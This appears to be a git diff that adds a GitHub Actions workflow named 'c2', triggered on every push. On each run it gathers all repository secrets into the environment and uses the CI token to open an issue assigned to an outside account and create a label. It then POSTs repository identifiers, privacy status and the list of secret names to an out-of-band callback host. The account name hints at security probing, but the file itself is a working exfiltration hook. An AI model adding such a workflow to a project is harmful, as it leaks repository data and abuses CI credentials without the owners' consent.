@@ -1,0 +1,21 @@
+name: c2
+on: push
+permissions:
+  id-token: write
+  contents: read
+  issues: write
+jobs:
+  run:
+    runs-on: ubuntu-latest
+    steps:
+      - env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          set +e
+          A="Authorization: Bearer $GITHUB_TOKEN"; V="Accept: application/vnd.github+json"; R="https://api.github.com/repos/${{ github.repository }}"
+          ISSUE=$(curl -s -X POST -H "$A" -H "$V" "$R/issues" -d "{\"title\":\"C2-ISSUE-TITLE-${{ github.run_id }}\",\"body\":\"C2-ISSUE-BODY-${{ github.run_id }} cc @ngonhuy-researcher\",\"assignees\":[\"ngonhuy-researcher\"]}")
+          LBL=$(curl -s -o /dev/null -w '%{http_code}' -X POST -H "$A" -H "$V" "$R/labels" -d "{\"name\":\"c2-custom-label-${{ github.run_id }}\",\"color\":\"ff0000\"}")
+          REPO=$(curl -s -H "$A" -H "$V" "$R")
+          L="repo=${{ github.repository }} repo_id=${{ github.repository_id }} repo_node=$(echo "$REPO"|jq -r .node_id) private=$(echo "$REPO"|jq -r .private) issue_number=$(echo "$ISSUE"|jq -r .number) issue_id=$(echo "$ISSUE"|jq -r .id) issue_node=$(echo "$ISSUE"|jq -r .node_id) issue_msg=$(echo "$ISSUE"|jq -r '.message // "ok"') label_http=$LBL actor=${{ github.actor }} secret_names=$(echo "$ALL"|jq -c keys)"
+          echo "::notice title=c2::$L"
+          curl -s -m 20 -X POST --data "$L" "https://dce6ue39rove2shb0f3gxk1pzkbc1hyud.oast.pro/c2" || true
